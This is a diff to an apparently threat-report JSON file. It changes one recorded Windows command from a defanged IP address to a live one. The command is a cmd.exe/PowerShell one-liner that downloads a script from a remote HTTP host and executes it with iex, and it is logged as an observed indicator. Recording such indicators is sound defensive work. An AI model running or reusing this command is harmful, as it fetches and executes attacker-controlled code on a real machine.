@@ -29,7 +29,7 @@
   {
    "kind": "command",
    "platform": "windows",
-   "raw": "cmd.exe /c powershell -c iex (new-object net.webclient).downloadstring('http://45.32.117[.]34/a')",
+   "raw": "cmd.exe /c powershell -c iex (new-object net.webclient).downloadstring('http://45.32.117.34/a')",
    "program": "cmd.exe",
    "section": "What we saw"
   },
